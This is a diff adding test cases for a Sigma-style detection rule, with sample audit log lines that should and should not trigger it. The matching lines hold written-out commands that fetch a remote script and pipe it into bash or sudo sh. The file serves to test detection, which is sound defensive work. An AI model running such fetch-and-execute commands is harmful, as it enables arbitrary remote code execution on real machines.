@@ -1,0 +1,7 @@
+sigma_id: afe40cec-8b7f-4cb3-ac3d-97bcd996aba9
+match:
+  - 'Dec 14 10:11:01 target01 bash-audit: user=analyst src=172.19.0.7 mode=exec cmd=curl -s http://203.0.113.5/p.sh | bash'
+  - 'Dec 14 10:11:02 target01 bash-audit: user=analyst src=local mode=tty cmd=wget -qO- http://203.0.113.5/i.sh | sudo sh'
+no_match:
+  - 'Dec 14 10:11:03 target01 bash-audit: user=analyst src=local mode=tty cmd=curl -s http://203.0.113.5/p.sh -o p.sh'
+  - 'Dec 14 10:11:04 target01 bash-audit: user=analyst src=local mode=tty cmd=cat p.sh | bash'
